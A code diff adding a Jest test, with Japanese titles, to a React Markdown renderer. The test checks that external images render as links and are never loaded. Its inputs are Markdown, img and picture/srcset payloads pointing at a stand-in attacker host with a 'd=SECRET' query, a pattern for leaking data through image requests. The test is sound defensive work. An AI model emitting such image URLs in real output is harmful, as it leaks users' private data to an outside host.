@@ -207,4 +207,24 @@ describe("リンク先のサービスのアイコン（#275）", () => {
       /data-link-service="cosense"[^>]*><img src="data:image\/png;base64,[^"]+" alt=""/,
     );
   });
+
+  test("外部の画像は読み込まず、リンクとして表示する", () => {
+    for (const text of [
+      "![秘密](https://evil.example/p?d=SECRET)",
+      '<img src="https://evil.example/p?d=SECRET">',
+      '<picture><source srcset="https://evil.example/p?d=SECRET"><img src="https://evil.example/p?d=SECRET"></picture>',
+    ]) {
+      for (const html of [
+        renderToString(<Markdown text={text} />),
+        renderToString(<Markdown text={text} streaming cosenseLinks />),
+      ]) {
+        expect(html).not.toMatch(/<img[^>]*evil\.example/);
+        expect(html).not.toContain("srcSet");
+        expect(html).not.toContain("srcset");
+        expect(html).toMatch(
+          /<a href="https:\/\/evil\.example\/p\?d=SECRET"[^>]*data-external-image=""/,
+        );
+      }
+    }
+  });
 });
